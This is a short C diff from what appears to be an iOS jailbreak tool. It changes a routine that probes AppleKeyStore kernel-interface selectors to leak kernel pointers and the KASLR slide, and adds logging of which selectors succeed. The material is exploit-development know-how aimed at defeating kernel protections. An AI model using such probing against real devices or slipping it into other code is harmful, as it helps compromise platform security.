@@ -235,11 +235,7 @@ static int aks_probe_selector(mach_port_t conn, const uint8_t handle[16],
 // log can tell "rejected" from "call never delivered".
 // v16: also record WHICH selectors answered KERN_SUCCESS (kr ok) and
 // what the actual "other" codes were, so `kr ok=2` is not a dead end.
-struct aks_selrec {
-    uint32_t sel;
-    uint32_t kr;
-    uint32_t used;   // last byte actually touched, or 0
-};
+// struct aks_selrec lives in jb_proto.h (shared with the launcher).
 #define AKS_OKREC_MAX 32
 #define AKS_OTHER_MAX 16
 
@@ -350,11 +346,17 @@ int jb_aks_probe(struct jb_aks_info *info)
             uint32_t krn = 0, nf = 0;
             int n = aks_probe_selector((mach_port_t)info->conn, h, sel,
                                        &slide, &krn, &nf);
-            aks_tally(info, krn, nf);
+            aks_tally(info, sel, krn, nf);
             kptrs += (uint32_t)n;
             if (kptrs && slide) break;
         }
         info->kptrs = kptrs;
+        info->okcnt = g_okcnt;
+        info->othercnt = g_othercnt;
+        for (uint32_t i = 0; i < g_okcnt; i++)
+            info->okrec[i] = g_okrec[i];
+        for (uint32_t i = 0; i < g_othercnt; i++)
+            info->other[i] = g_other[i];
         return 0;
     }
 
